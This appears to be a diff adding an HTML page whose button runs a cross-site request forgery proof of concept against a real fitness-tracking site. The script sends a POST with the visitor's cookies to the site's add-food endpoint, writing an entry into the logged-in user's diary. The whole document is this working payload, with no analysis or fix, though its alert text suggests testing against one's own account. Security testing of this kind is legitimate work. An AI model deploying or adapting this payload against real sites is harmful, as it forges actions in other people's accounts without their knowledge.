@@ -1,0 +1,22 @@
+<button id="csrfTest">CSRF Test</button>
+
+<script>
+document.getElementById('csrfTest').addEventListener('click', () => {
+  fetch('https://www.myfitnesspal.com/diary/add-food', {
+    method: 'POST',
+    credentials: 'include', // Sends cookies
+    headers: {
+      'Content-Type': 'application/x-www-form-urlencoded'
+    },
+    body: 'food_id=12345&meal_type=Breakfast&date=2025-09-02'
+  })
+  .then(res => {
+    if(res.ok) {
+      alert('CSRF request sent! Check your diary entry in your own account.');
+    } else {
+      alert('CSRF blocked or failed');
+    }
+  })
+  .catch(err => console.error(err));
+});
+</script>
